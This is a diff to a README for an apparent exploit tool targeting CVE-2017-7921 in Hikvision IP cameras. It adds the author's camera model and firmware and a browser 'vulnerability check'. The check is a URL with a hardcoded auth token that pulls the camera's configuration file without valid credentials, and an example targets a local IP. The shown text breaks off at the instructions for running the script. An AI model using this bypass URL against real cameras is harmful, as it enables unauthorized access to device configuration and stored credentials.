@@ -2,13 +2,19 @@
 Exploits the CVE-2017-7921 vulnerability. Only works on semi-old firmwares like mine. On older firmwares you can use [hikvision-keygen](https://github.com/nnsee/hikvision-keygen)
 
 ## My device
-- Model:
-- Firmware version:
+- Model: DS-2CD2322WD-I
+- Firmware version: V5.4.3
 
 ## ¿Your device is vulnerable?
 Run on your browser search bar:
 ```
+http://<camera_ip>/System/configurationFile?auth=YWRtaW46MTEK
 ```
+For example:
+```
+http://192.168.0.14/System/configurationFile?auth=YWRtaW46MTEK
+```
+If a file is downloaded, is vulnerable.
 ## How to run the script
 On Linux or Windows (with WSL)
 ```
